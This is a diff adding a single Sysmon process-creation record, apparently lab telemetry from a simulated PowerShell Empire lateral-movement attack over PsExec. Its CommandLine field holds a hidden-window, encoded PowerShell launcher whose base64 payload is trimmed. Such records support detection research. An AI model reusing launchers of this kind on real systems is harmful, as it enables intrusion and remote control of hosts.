@@ -1,0 +1,10 @@
+{
+  "@timestamp": "2020-09-20T16:16:57.124Z",
+  "EventID": 1,
+  "Channel": "Microsoft-Windows-Sysmon/Operational",
+  "Hostname": "WORKSTATION6.theshire.local",
+  "Image": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+  "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+  "CommandLine": "C:\\Windows\\System32\\WindowsPowershell\\v1.0\\powershell  -noP -sta -w 1 -enc  SQBmACgAJABQAFMAVgBFAHIAUwBpAE8AbgBUAGEAYgBsAEUALgBQAFMAVgBFAFIAcwBJAE8AbgAuAE0AYQBqAG8AcgAgAC0ARwBFACAAMwApAHsAJAA0ADMARABl...(trimmed)",
+  "dataset": "empire_psexec_dcerpc_tcp_svcctl"
+}
